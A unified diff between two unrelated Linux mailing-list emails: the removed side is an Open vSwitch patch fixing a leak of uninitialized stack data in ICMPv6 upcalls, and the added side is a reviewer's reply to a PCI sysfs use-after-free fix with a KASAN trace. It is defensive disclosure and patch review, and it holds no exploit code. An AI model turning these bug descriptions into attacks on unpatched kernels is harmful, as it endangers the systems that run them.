@@ -1,101 +1,112 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=74.125.227.138
+Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=205.220.168.131
 ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
-	t=1797852516;
-	b=TtRy6Q70El7bkCOEbr9lwm511qYin/7Obw9gTbtNg9hjrxc3cUBKBmKQyDYUOQVymURE
-	 DrfQxlCEi3FGcioXw64P9CFN/zA7ONo4UUkr5DSanflNRaeB6zfKxuBG4pmlN8wRTxd9K
-	 hFEWTF8UPu8z6dm6FWBlfUQKY1+sfhLO4Kjx/Mar4B5swBtroMDCcZG8+RWypsG1z0ZGU
-	 7c+Dzveu6rn6i4lNZoMVTJIxM9LACkL/n7giDgqMS/U+mwhJiMbl9y3m09dXqRKUri9B7
-	 LllvlFXlp8//HVNFJhHAvHoaQQnmuC6nvbGHzbwu7ahVyi1EEqSrYI5zbKA54Ug8Glw==
+	t=1797852647;
+	b=IaC8WfHFnDChuOG7pKkDXXj5wOTyVAgmqmQHOdWqhrM3Dtwu2j5rnHcFRPbH9/9bOv7O
+	 rzKznrBttEogYBopkrMGNHsX3ErAXWm/UqQjnxWUah+E6uSptz69VA9PvhlB0FcfOpWK9
+	 0fLP/j01Q9SlOlFwxizulB4Bb8KVKD7a9c3DUrW1MrDORHZ6SmeNgYkgM1GarEYGhw9Bz
+	 M8bfVeH9zVifTlKnBZr7YmSiesznDDrMTjgANYfkXqf0U1JNkCVZkNnIuOJfUR/XVVv7q
+	 /5Qmaao9PJPoh12ZNa9G50VKICc3imPIB3DdfAFILQKWDRTfu37wTkml4/hes0oBQqQ==
 ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1797852516;
-	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
-	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:Received:
-	 From:To:Cc:Subject:Date:Message-Id:X-Mailer:MIME-Version:
-	 Content-Transfer-Encoding;
-	bh=3fdvy6WnEb9gwweKKdyxi9U5+kVmiiT6a+0DsjXEI5I=;
-	b=EmkPKp8sDY6NO8zj2PcR4l9mN2Rp6gJVsxnvaCmfZ8986/w0DfdmJAPyA6elqWITDDZ0
-	 hsKU6GffQ2lSeXiEySeTD7dXViLz5ci6TB5xhjGp5RzO8wpYqboXNkjfYw9JczuJ5DbOK
-	 +oceLsOWqs0/TiCo88I3vwcHaYpoFet8HIS66H10tGVW7bkPE344gBX9M2x9O221kpY1e
-	 QGQ5GnJ1Y94qYIK9JFUrF7fxE2gR6cjQFOI4JGD7YKIPOQw0Vmfc7gGJF4bY16t7J/4Os
-	 E5LlmonOzw47T7ETEqztTzpp8yMfDR/RUE9Qy1pXJgbGOXIGTuXR62HoUeXKi61J6Lg==
+	a=rsa-sha256; c=relaxed/relaxed; t=1797852647;
+	h=DMARC-Filter:Received:DKIM-Signature:Received:Received:
+	 DKIM-Signature:X-Google-DKIM-Signature:X-Forwarded-Encrypted:
+	 X-Gm-Message-State:X-Gm-Gg:X-Received:X-Received:Received:Message-ID:
+	 Date:MIME-Version:User-Agent:Subject:To:Cc:References:
+	 Content-Language:From:In-Reply-To:Content-Type:
+	 Content-Transfer-Encoding:X-Proofpoint-Spam-Details-Enc:
+	 X-Proofpoint-GUID:X-Proofpoint-Spam-Info:X-Authority-Analysis:
+	 X-Proofpoint-ORIG-GUID:X-Proofpoint-Virus-Version:
+	 X-Proofpoint-Spam-Details;
+	bh=q3wvRMIyrVZsNMYjszHtKfmdYdpQ9ktFE4poucqs9+I=;
+	b=GrQwNr60jVk1lmseKbs5CBtuqKx2CgoPILvXpL6shey4nXgiLIEUYuiw7od9SrmLGS0+
+	 kTGOPnT8IOoYuCnIwt4sUkN/X+Ndst5yoBmF22RrjFAG6DibGLo8DyupxNe3q5+Nu8TsD
+	 6X10zXBKa1eLNoRlzY0Jm8Kvas8YQvKsf/3/a7+Cs8ChaFQ80Y/M85A6+05yQwkH2bLb4
+	 zaIqIfhvTpTyPAPPYJgATqV1E2I+mN4M6AmTzcTLA/1rsT1muEp0rz2iK6DsxLwZ//35f
+	 fC70fWENlC4y84W31JvNTFXSPuih3tsoX/jctr2sGSVO3zSzO/r5sO7ya3GkKuElzhA==
 ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
-	dmarc=pass header.from=gmail.com;
-	spf=pass smtp.mailfrom=gmail.com;
-	dkim=pass header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=XKKKkTow;
-	arc=none smtp.remote-ip=74.125.227.138
-Received: from mail-pj2-f10.google.com (mail-pj2-f10.google.com [74.125.227.138])
-	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
+	dmarc=pass header.from=oss.qualcomm.com;
+	spf=pass smtp.mailfrom=oss.qualcomm.com;
+	dkim=pass header.d=qualcomm.com header.i=@qualcomm.com header.a=rsa-sha256 header.s=qcppdkim1 header.b=pG5U6y8D;
+	dkim=pass header.d=oss.qualcomm.com header.i=@oss.qualcomm.com header.a=rsa-sha256 header.s=google header.b=GmNhZwgj;
+	arc=none smtp.remote-ip=205.220.168.131
+Received: from mx0a-0031df01.pphosted.com (mx0a-0031df01.pphosted.com [205.220.168.131])
+	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 6FA22606A337
-	for <stable@vger.kernel.org>; Mon, 21 Dec 2026 11:28:35 +0000 (UTC)
-DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 6FA22606A337
-Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=gmail.com
-Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=gmail.com
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id C26DC606A31A
+	for <stable@vger.kernel.org>; Mon, 21 Dec 2026 11:30:46 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org C26DC606A31A
+Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=oss.qualcomm.com
+Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=oss.qualcomm.com
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=XKKKkTow
-Received: by mail-pj2-f10.google.com with SMTP id 98e67ed59e1d1-3b50fdbb269so1208398a91.1
-        for <stable@vger.kernel.org>; Mon, 21 Dec 2026 03:28:35 -0800 (PST)
+	dkim=pass (2048-bit key) header.d=qualcomm.com header.i=@qualcomm.com header.a=rsa-sha256 header.s=qcppdkim1 header.b=pG5U6y8D;
+	dkim=pass (2048-bit key) header.d=oss.qualcomm.com header.i=@oss.qualcomm.com header.a=rsa-sha256 header.s=google header.b=GmNhZwgj
+Received: from pps.filterd (m0279862.ppops.net [127.0.0.1])
+	by mx0a-0031df01.pphosted.com (8.18.1.11/8.18.1.11) with ESMTP id 6BL9ngaH803971
+	for <stable@vger.kernel.org>; Mon, 21 Dec 2026 11:30:46 GMT
+DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed; d=qualcomm.com; h=
+	cc:content-transfer-encoding:content-type:date:from:in-reply-to
+	:message-id:mime-version:references:subject:to; s=qcppdkim1; bh=
+	q3wvRMIyrVZsNMYjszHtKfmdYdpQ9ktFE4poucqs9+I=; b=pG5U6y8DXilen9/U
+	q43D81xJIUP+PtR6SMom95Va8zvZtOQCl4poMaopdzdZ2vXisf5Tx5pHMTbldy3s
+	D0KQnxP5bxbHZ9yT3Tm8EatGWXWw958zwCUbrl3iO6d+yV7LLfrsDjBXnwherrNl
+	gDriGEbca1lKpbAdMaMp/zk5aLACEp62xhQJtRM1ALaVMfyCtxgzgIkT+7+da/P/
+	HFY0MP1X8viNma5XxasiTbdbGsw9UlSxavPaHWEMLB9bbEpYWUlMP85lCxH6OT//
+	IdGBNhEHRCuZl9eqwJqg5+LrrMXziCjTH7ajau/rX54kViKQUK+/pbWIB/Qaa52S
+	TzrvBw==
+Received: from mail-pl1-f198.google.com (mail-pl1-f198.google.com [209.85.214.198])
+	by mx0a-0031df01.pphosted.com (PPS) with ESMTPS id 4jpy3rh07c-1
+	(version=TLSv1.3 cipher=TLS_AES_128_GCM_SHA256 bits=128 verify=NOT)
+	for <stable@vger.kernel.org>; Mon, 21 Dec 2026 11:30:45 +0000 (GMT)
+Received: by mail-pl1-f198.google.com with SMTP id d9443c01a7336-2f71d93650aso11089885ad.0
+        for <stable@vger.kernel.org>; Mon, 21 Dec 2026 03:30:45 -0800 (PST)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=gmail.com; s=20260707; t=1797852515; x=1798457315; darn=vger.kernel.org;
-        h=content-transfer-encoding:mime-version:message-id:date:subject:cc
-         :to:from:from:to:cc:subject:date:message-id:reply-to:content-type;
-        bh=3fdvy6WnEb9gwweKKdyxi9U5+kVmiiT6a+0DsjXEI5I=;
-        b=XKKKkTowy1I+pfXvdIKVevwe5yFSH2DDa2GIx5Qg3+DkWjbMb3DLPsosSfpdwGo8uJ
-         4O6mfCnbxOA5fDx1G8KCNIU7KZVXEbql5FE1fzZU9rVR5yNs1//sMvSl0HgfgU3gyuPB
-         x09DEgpnOjUMxakR9dZZaFIIQKZPfwMCEArp/aWV/lgY0OnaatcIFg2CFqJE+SUqcznA
-         OI4IPyBkBWHeWhi2aYXLIaQEOKGyehOTtimDsHKy+FUOdqBhAZZEsFj1fUw+8WrS/WSe
-         gvzStsM/kN8jbytUrkFrvD+QnL3QReEGU3oty27jgt92aF+3RA4Bh6a/RgJaaRuDv2gU
-         NKOQ==
+        d=oss.qualcomm.com; s=google; t=1797852645; x=1798457445; darn=vger.kernel.org;
+        h=content-transfer-encoding:content-type:in-reply-to:from
+         :content-language:references:cc:to:subject:user-agent:mime-version
+         :date:message-id:from:to:cc:subject:date:message-id:reply-to
+         :content-type;
+        bh=q3wvRMIyrVZsNMYjszHtKfmdYdpQ9ktFE4poucqs9+I=;
+        b=GmNhZwgjEP/henNJEQj2ZMmQzz4dCWsCF7kdTxtYVorRZh5GtV1F6ieVz8UifJpfl9
+         dbOkLBFmVE/3ABKQHvJErffG89T35yoJEGVQYXQOejso0MdEl948XjOZlrMpxhsQJdtN
+         jPlCNmuQxFkeXWqYskCKUA5XzPbr5suQok/vHaUoaobi2C9fgAGsinavaR2ohTosZKp8
+         kyPkNShrzfGrsWhhDxLY1eRTqCm6LmGCB939XF7xOG/OZngR45y2dvJe3tDuP0IsvEz3
+         rheJviXIeYyIeJMeohEMLs8myJJ1FGdC+Y/qdRWAsEW533jMZ8x36YwyL3y4/R6hUJ2O
+         BJ8g==
 X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=1e100.net; s=20260707; t=1797852515; x=1798457315;
-        h=content-transfer-encoding:mime-version:message-id:date:subject:cc
-         :to:from:x-gm-gg:x-gm-message-state:from:to:cc:subject:date
+        d=1e100.net; s=20260707; t=1797852645; x=1798457445;
+        h=content-transfer-encoding:content-type:in-reply-to:from
+         :content-language:references:cc:to:subject:user-agent:mime-version
+         :date:message-id:x-gm-gg:x-gm-message-state:from:to:cc:subject:date
          :message-id:reply-to:content-type;
-        bh=3fdvy6WnEb9gwweKKdyxi9U5+kVmiiT6a+0DsjXEI5I=;
-        b=OYfvWi5QaXHPZd8GjCSKlfnmW2txwOBc91DGqpMNc/AVFlsU1frPZsvwtCviCoxs2S
-         6MiBqwSG91tkfa1+26oBJq9XJU9UAwCY85NuIVYmQ3h72kbE9ouJoPS6VN7fY65N9k0L
-         HL/DRBr/ihGFVzlbrwh7vCChhPphfNxFoAehCcc3oDJHoTwFk6lU6x+6TzYoUawWcONa
-         /LC7NB3imlPg2mJn1mMfCTkqQGnl2VN0TvGmMnJQe3VuQCGYmqupC8kKZtzgBDuPJL+c
-         EoQDvJ24wns45x1y6tJEJzwBdPQHABiSL+LFOShK3TtxpOOKDHQZJ8IRhqXCw6HsEzea
-         33SQ==
-X-Forwarded-Encrypted: i=1; AL+hErGjPxiz+DkV21XUtjv8dmqDb6sGCCyTOl/BDgpqjSZPHqiJWKPGsjx5PQmRTFEUfoq3m7mTjiE=@vger.kernel.org
-X-Gm-Message-State: AB4q+uECkPJzfFMxcvSFzU01vpOc2dX+deriLnRHpU7/jM8YYIuISImi
-	FUHl0DxTIbV/e92Sos406acePoWXACL33pcvuMphi/dL0iLd2at3ccJR
-X-Gm-Gg: AZFdTZfXZb/aC5zoAzfEwLu64iwMocvMXZG8jwVpMF+YAnlt4HXg/0RmeMjcVjFJmpK
-	S53sY5LR5mkWLxQ8nk0QaBiRpS1o0mNKT1BZV1OZaMqU7EvaTFDqalHq9b3FJ/F+FfPefycZWIU
-	QdRiyp66veT24qrqfB5g/dCp07wdwv6a7zbey0ZtRGYlBswtqpM/YILoOxfjFYq8ZzzYVe0Hv81
-	pCpqwwcCQ6qhS/0di0VYtBQTB4aUTjxcavFnTg1hDRfmBdl0sOh7gWQm+DF/oYq92YvlPJG9uri
-	w2XYtdw6w46MwPKib8gNGG1XrY4N9axQjMsjMxI4ZCC8EZA0WmURDRkIju0lmCmBRnljRz8l2e0
-	eDM2kTUjSLLw3OmC83zTR3dMIPGcuixOe5UE+Sjo3IhB7oBIi+c6zNCYKNy/KtA7xNwTvDSD034
-	eeCVGhyDlbJUh2PQxoi8Wbv2urbB5RkH+FGuKMSX0JUlZoMRf4KQgr+Zf56yDUd++YGTYm4IKZg
-	gIHLMWJ/NwCGxW3kEaxv8GArw6QIs6p2ltAmPgcofEbIzou0WAQJReNbz/41zPO1hQga9cVgEcl
-	QMNQZDJWmzKXOMD+2gDdjg5rGVtoZW32zBDgfezZ3rbp9LX3lyy2N2HtCjY=
-X-Received: by 2002:a17:90b:3c8d:b0:3b9:9e2b:7257 with SMTP id 98e67ed59e1d1-3b9b3a8bab6mr5553730a91.19.1797852514593;
-        Mon, 21 Dec 2026 03:28:34 -0800 (PST)
-Received: from amax.cluster.local ([115.233.223.43])
-        by smtp.gmail.com with ESMTPSA id 98e67ed59e1d1-3bb7c841951sm5832592a91.14.2026.12.21.03.28.29
-        (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
-        Mon, 21 Dec 2026 03:28:34 -0800 (PST)
-From: l1za0.sec@gmail.com
-To: aconole@redhat.com
-Cc: echaudro@redhat.com,
-	i.maximets@ovn.org,
-	davem@davemloft.net,
-	edumazet@kernel.org,
-	kuba@kernel.org,
-	pabeni@redhat.com,
-	horms@kernel.org,
-	netdev@vger.kernel.org,
-	dev@openvswitch.org,
-	linux-kernel@vger.kernel.org,
-	Haocheng Yu <l1za0.sec@gmail.com>,
-	Yihe Zhang <l1zao@zju.edu.cn>,
-	stable@vger.kernel.org
-Subject: [PATCH v2] net: openvswitch: only export ND data for zero ICMPv6 code
-Date: Mon, 21 Dec 2026 19:28:17 +0800
-Message-Id: <20261221112817.585657-1-l1za0.sec@gmail.com>
-X-Mailer: git-send-email 2.30.2
+        bh=q3wvRMIyrVZsNMYjszHtKfmdYdpQ9ktFE4poucqs9+I=;
+        b=MsRHSfKfyBdn2/T/xJWyPQWjLIPyKyYZFS9AioiHv84YDkYQgQpLxwKXVD2uYB3zFn
+         l3ZrAHGYKzSV8WukCEVnPSaATl65ULCMWna7Hfe+abR6Yg4SFSc2iyjCTK5M7WYI83MX
+         tOTkq95H38CCx7Fiak/ibDtD+k1TB3ZjSlM49YcJRhFmuG8qx9cYWqAVFR4M4X7N1T9Z
+         znq5tA3mQtoh3bL+zCUF7/Wg318rqAGHdUM6kbFi2JVZPJGEKPjIssQkKg6pnBZKmKOq
+         XDtdxtCVpRpDBSBlrhyomMbjM/24nlhoLFXfdMZxie/d7nvOu+QxZwD4culmYY/pEZ0r
+         z/ng==
+X-Forwarded-Encrypted: i=1; AL+hErE/Wf1jevOJwgzWUH6h77ghFzwPh1cNH1Z7DI47mjuYJ1cIoYpJUSOQyGPAvkAty2wRf4yCpjs=@vger.kernel.org
+X-Gm-Message-State: AB4q+uGoTQKtaf0iwl/vnMZBCioePiVEd8Lj0YRFEiVomvkX5OCOsmNI
+	udVxd/SFdVHqdRX/4+uoYbFUGVlbjPqSIIU107FHnrC1lq+flhfTFtYov+Bg2iXOy07VLXLRCOd
+	iOB517GNC617lyVd+YkaUXdzf5n5GeO2rjJnJ6mCyGHKQxpmqaZWzzoM4gPM=
+X-Gm-Gg: AZFdTZckuDiv3n2VSaLSMb36z6Xqk4lh5Nc/hBwJNoKN13BPM94b0rWCXFAw0X/x8rq
+	0vq5yeNbuSwAuDmgaXFKnsu24vNtBk+oO/lc2/uEDzzajjPNvo9jn5Ih3/2a8CeEqMIyV4nbw/n
+	rfTtT/HEPxSI+wSEi4tyZC4vUs7CCjKpB90uOLyYDs61Cw3M0h2bMfOud0xOKRMBVRN9cxzLH1k
+	58X+XkC9LKHAtLTln5nspwyGYMCJThDxhleGlz0MBwTuLKwhV9F6mixjX7Wte07owVm5sZyNSfK
+	TiesfDKD4CmE9YD0/28ez2yCP9vItnpm89jnOXanm/g1v00/PKovC+H8VWU+siYB96cQNdxCJBU
+	UuObaWXxeotQyKkmUcP6UZze9QPQFlahVfvtPtIq49k22H0ebD+zrJUbsFSUVnKf8JZ2j3R6N5p
+	vOP0j7DVyMZqC+uRyxPg==
+X-Received: by 2002:a17:902:e544:b0:2f7:23cb:d1fc with SMTP id d9443c01a7336-2f723cbe279mr27765465ad.31.1797852645045;
+        Mon, 21 Dec 2026 03:30:45 -0800 (PST)
+X-Received: by 2002:a17:902:e544:b0:2f7:23cb:d1fc with SMTP id d9443c01a7336-2f723cbe279mr27765225ad.31.1797852644488;
+        Mon, 21 Dec 2026 03:30:44 -0800 (PST)
+Received: from [10.218.42.145] ([202.46.22.19])
+        by smtp.gmail.com with ESMTPSA id d9443c01a7336-2f58a072dd7sm44842075ad.0.2026.12.21.03.30.41
+        (version=TLS1_3 cipher=TLS_AES_128_GCM_SHA256 bits=128/128);
+        Mon, 21 Dec 2026 03:30:44 -0800 (PST)
+Message-ID: <cd8421df-39ec-4e53-8bd0-b71a60c415b0@oss.qualcomm.com>
+Date: Mon, 21 Dec 2026 17:00:40 +0530
 X-Mailing-List: stable@vger.kernel.org
 List-Id: <stable.vger.kernel.org>
 List-Post: <mailto:stable@vger.kernel.org>
@@ -105,730 +116,180 @@ List-Unsubscribe: <mailto:stable+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:stable+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
-Content-Transfer-Encoding: 8bit
+User-Agent: Mozilla Thunderbird
+Subject: Re: [PATCH] PCI/sysfs: Hold device reference across
+ device_remove_file_self() in remove_store()
+To: Gaobin Huang <huanggaobin23@semi.ac.cn>, bhelgaas@google.com,
+        linux-pci@vger.kernel.org
+Cc: tj@kernel.org, lukas@wunner.de, linux-kernel@vger.kernel.org,
+        stable@vger.kernel.org
+References: <20261221102306.85428-1-huanggaobin23@semi.ac.cn>
+Content-Language: en-US
+From: Krishna Chaitanya Chundru <krishna.chundru@oss.qualcomm.com>
+In-Reply-To: <20261221102306.85428-1-huanggaobin23@semi.ac.cn>
+Content-Type: text/plain; charset=UTF-8
+Content-Transfer-Encoding: 7bit
+X-Proofpoint-Spam-Details-Enc: AW1haW4tMjYxMjIxMDAyOSBTYWx0ZWRfX5odlSTtFULY2
+ DyDFC95OQuM7dRXF81vbVazSgv2djFoPjjhEHBzNt0DDkirohWH1vB9UKByVjJKbyrnlPuF2lq9
+ qKvhVpL2HkjODMT4UE+f5jTmJoBrGgwNQjsE9b9IHYbDaO2HIFvJFPnQNKHzHau8q1gZv7/CHrR
+ +Djhl8/dC0UsXnx5e5zAPXrfKaCvrnrTVU+P6LbExzPJ/g3D2sZm6WAECxNYgmyoAaYs/VO9Fq9
+ xKKvGozNz3ZItyKwVObefpJVf+9lov9stbU2JgmQ9UbYe2xc5nU0SIwjLYsXsomwXQ0/hmq15rr
+ m9Mduetb/LPrEi7iQnIfeNsFeP8zb4lSUKYeCHM+FXKXn021m4AYBOHva5GalagHlmKeBrsYhWX
+ pJF3mPd267jD8w9luvFSgc+F9BQMCBEmDYFzvXqWv4zABdqjRLKhvMdNUYcULQ9/9GNQgMJoi1d
+ RUSyNWFBNdXCLFqy1zg==
+X-Proofpoint-GUID: CFZwUy3R81PISTWY6tzvjE7Lc7TZiSd9
+X-Proofpoint-Spam-Info: AW1haW4tMjYxMjIxMDAyOSBTYWx0ZWRfX1q1yCCe4L3Ve
+ hKKkLFhILQ6Yh58NscP41sLhkPHMN4qlLhV8uXhYRNktRxP68x1xa8RmmQMEMjomMn68howcfKV
+ qr7XzP4G12xP+pExd4QCM1QX7r2OESU=
+X-Authority-Analysis: v=2.4 cv=GYSCDgXL c=1 sm=1 tr=0 ts=6b290de5 cx=c_pps
+ a=MTSHoo12Qbhz2p7MsH1ifg==:117 a=fChuTYTh2wq5r3m49p7fHw==:17
+ a=IkcTkHD0fZMA:10 a=pUM-KoujPXoA:10 a=s4-Qcg_JpJYA:10
+ a=VkNPw1HP01LnGYTKEx00:22 a=u7WPNUs3qKkmUXheDGA7:22 a=_K5XuSEh1TEqbUxoQ0s3:22
+ a=VwQbUJbxAAAA:8 a=4wIvLBteUje-3LSWEn0A:9 a=QEXdDO2ut3YA:10
+ a=GvdueXVYPmCkWapjIL-Q:22
+X-Proofpoint-ORIG-GUID: CFZwUy3R81PISTWY6tzvjE7Lc7TZiSd9
+X-Proofpoint-Virus-Version: vendor=baseguard
+ engine=ICAP:2.0.293,Aquarius:18.0.1176,Hydra:6.1.138,FMLib:17.12.100.49
+ definitions=2026-12-21_03,2026-12-18_01,2025-10-01_01
+X-Proofpoint-Spam-Details: rule=outbound_notspam policy=outbound score=0
+ lowpriorityscore=0 spamscore=0 adultscore=0 suspectscore=0 phishscore=0
+ malwarescore=0 impostorscore=0 priorityscore=1501 clxscore=1015 bulkscore=0
+ classifier=typeunknown authscore=0 authtc= authcc= route=outbound adjust=0
+ reason=mlx scancount=1 engine=8.22.0-2612040000 definitions=main-2612210029
+
+
+
+On 12/21/2026 3:53 PM, Gaobin Huang wrote:
+> Commit bc6caf02ccce ("pci: use device_remove_file_self() instead of
+> device_schedule_callback()") replaced device_schedule_callback() with
+> device_remove_file_self() in remove_store():
+>
+> 	if (val && device_remove_file_self(dev, attr))
+> 		pci_stop_and_remove_bus_device_locked(to_pci_dev(dev));
+>
+> Unlike device_schedule_callback(), which took an explicit kobject
+> reference before running asynchronously, device_remove_file_self()
+> breaks the kernfs active protection on the remove attribute without
+> holding a reference on @dev.
+>
+> When remove_store() on a child PCI device races with concurrent
+> removal of an ancestor PCI bridge (e.g., concurrent writes to a parent
+> bridge's and child endpoint's sysfs remove attributes, or hot-unplug):
+>
+>   1. The child remove_store() calls device_remove_file_self(),
+>      allowing device_del() on the child to proceed without waiting,
+>      and then blocks on pci_lock_rescan_remove().
+>   2. The ancestor removal holds pci_rescan_remove_lock, recursively
+>      runs pci_remove_bus_device() -> pci_destroy_dev() on the child,
+>      and drops the last reference via put_device(), freeing the child
+>      struct pci_dev synchronously.
+>   3. The child remove_store() acquires pci_rescan_remove_lock and
+>      passes the freed struct pci_dev to pci_stop_and_remove_bus_device():
+>
+> 	BUG: KASAN: slab-use-after-free in pci_stop_bus_device+0x1c/0xd0
+> 	Read of size 8 at addr ffff88810530e018
+> 	Call Trace:
+> 	 pci_stop_bus_device+0x1c/0xd0
+> 	 pci_stop_and_remove_bus_device+0x35/0x70
+> 	 pci_stop_and_remove_bus_device_locked+0x1f/0x30
+> 	 remove_store+0xf9/0x110
+> 	Freed by task 117:
+> 	 kfree+0x179/0x530
+> 	 device_release+0x81/0x140
+> 	 put_device+0x24/0x30
+> 	 pci_remove_bus_device+0x1c1/0x1e0
+> 	 pci_remove_bus_device+0x64/0x1e0
+> 	 pci_stop_and_remove_bus_device_locked+0x1f/0x30
+> 	 remove_store+0xf9/0x110
+>
+> Take a pci_dev reference with pci_dev_get() before calling
+> device_remove_file_self() and release it with pci_dev_put() after
+> pci_stop_and_remove_bus_device_locked() returns, keeping the struct
+> pci_dev (and its pci_bus reference) alive until removal finishes.
+>
+> Also return early in pci_stop_and_remove_bus_device() if
+> PCI_DEV_REMOVED is already set so a racing caller that loses the
+> pci_rescan_remove_lock does not issue spurious config-space accesses
+> in pci_stop_dev() -> pci_pme_active() against an already-removed
+> device.
+>
+> Fixes: bc6caf02ccce ("pci: use device_remove_file_self() instead of device_schedule_callback()")
+> Cc: stable@vger.kernel.org
+> Signed-off-by: Gaobin Huang <huanggaobin23@semi.ac.cn>
+> ---
+> Tooling note:
+> Surfaced during automated QEMU/KVM lifecycle testing.  An AI coding
+> assistant helped draft the initial analysis, patch, and changelog;
+> I reviewed all code changes and verified the fix under KASAN+LOCKDEP
+> in KVM.
+>
+>  drivers/pci/pci-sysfs.c | 9 +++++++--
+>  drivers/pci/pci.h       | 5 +++++
+>  drivers/pci/remove.c    | 2 ++
+>  3 files changed, 14 insertions(+), 2 deletions(-)
+>
+> diff --git a/drivers/pci/pci-sysfs.c b/drivers/pci/pci-sysfs.c
+> index 1f21856aa..a8323be85 100644
+> --- a/drivers/pci/pci-sysfs.c
+> +++ b/drivers/pci/pci-sysfs.c
+> @@ -515,13 +515,18 @@ static struct device_attribute dev_attr_dev_rescan = __ATTR(rescan, 0200, NULL,
+>  static ssize_t remove_store(struct device *dev, struct device_attribute *attr,
+>  			    const char *buf, size_t count)
+>  {
+> +	struct pci_dev *pdev = to_pci_dev(dev);
+>  	unsigned long val;
+>  
+>  	if (kstrtoul(buf, 0, &val) < 0)
+>  		return -EINVAL;
+>  
+> -	if (val && device_remove_file_self(dev, attr))
+> -		pci_stop_and_remove_bus_device_locked(to_pci_dev(dev));
+> +	if (val) {
+> +		pci_dev_get(pdev);
+> +		if (device_remove_file_self(dev, attr))
+> +			pci_stop_and_remove_bus_device_locked(pdev);
+> +		pci_dev_put(pdev);
+
+Since pci_stop_and_remove_bus_device_locked()has multiple callers, have we
+checked whether similar races are possible in other paths? Is the reference
+handling required specifically in remove_store()because
+device_remove_file_self()drops kernfs active protection?
+
+- Krishna Chaitanya.
+
+> +	}
+>  	return count;
+>  }
+>  static DEVICE_ATTR_IGNORE_LOCKDEP(remove, 0220, NULL,
+> diff --git a/drivers/pci/pci.h b/drivers/pci/pci.h
+> index ba3c3fddd..71f9eaa31 100644
+> --- a/drivers/pci/pci.h
+> +++ b/drivers/pci/pci.h
+> @@ -840,6 +840,11 @@ static inline bool pci_dev_test_and_set_removed(struct pci_dev *dev)
+>  	return test_and_set_bit(PCI_DEV_REMOVED, &dev->priv_flags);
+>  }
+>  
+> +static inline bool pci_dev_is_removed(const struct pci_dev *dev)
+> +{
+> +	return test_bit(PCI_DEV_REMOVED, &dev->priv_flags);
+> +}
+> +
+>  static inline void pci_dev_allow_binding(struct pci_dev *dev)
+>  {
+>  	set_bit(PCI_DEV_ALLOW_BINDING, &dev->priv_flags);
+> diff --git a/drivers/pci/remove.c b/drivers/pci/remove.c
+> index e711ac1d4..e61dee324 100644
+> --- a/drivers/pci/remove.c
+> +++ b/drivers/pci/remove.c
+> @@ -126,6 +126,8 @@ static void pci_remove_bus_device(struct pci_dev *dev)
+>  void pci_stop_and_remove_bus_device(struct pci_dev *dev)
+>  {
+>  	lockdep_assert_held(&pci_rescan_remove_lock);
+> +	if (pci_dev_is_removed(dev))
+> +		return;
+>  	pci_stop_bus_device(dev);
+>  	pci_remove_bus_device(dev);
+>  }
+>
+>
 
-From: Haocheng Yu <l1za0.sec@gmail.com>
-
-The packet parser initializes the neighbor discovery fields only for
-solicitation and advertisement messages with code zero. The netlink
-serializer currently emits those fields based on the type alone, so an
-upcall for a nonzero code can expose uninitialized key data.
-
-Use the same neighbor discovery predicate as the parser when deciding
-whether to emit the ND attribute.
-
-Reported-by: Yihe Zhang <l1zao@zju.edu.cn>
-Fixes: 7c988176b6c1 ("net: openvswitch: fix overwriting ct original tuple for ICMPv6")
-Cc: stable@vger.kernel.org
-Signed-off-by: Haocheng Yu <l1za0.sec@gmail.com>
----
-v2:
-- No code changes from v1. Add the runtime validation summary and the
-  complete reproducer below.
-
-Testing:
-Validated on Linux 7.4.0-rc7 at commit
-9e74372f2d5d53703018ea93805f0f3315399193 in a QEMU x86_64 guest with
-CONFIG_OPENVSWITCH=y, CONFIG_INET6_AH disabled and CONFIG_INIT_STACK_NONE=y.
-The boot log reported stack auto-initialization off. No sanitizer or
-pattern-initialization build was used.
-
-The reproducer creates an empty Open vSwitch datapath and internal vport,
-injects a valid-checksum IPv6 Neighbor Solicitation with type 135 and
-nonzero code 1, and decodes the resulting miss upcall. In five fresh boots
-before the patch, every upcall reported ICMPv6 type 135/code 1 and contained
-a 28-byte OVS_KEY_ATTR_ND attribute. Its target, source-link-layer and
-target-link-layer fields contained nonzero stack data in every run (15 to 18
-of the 28 bytes were nonzero), differing between boots and matching neither
-the injected packet nor its link-layer addresses.
-
-With this patch applied, the same frozen reproducer ran in ten fresh boots.
-Every upcall still reported ICMPv6 type 135/code 1, but OVS_KEY_ATTR_ND was
-absent in all ten runs. The reproducer below is complete and is not part of
-the commit.
-
- net/openvswitch/flow_netlink.c | 3 +--
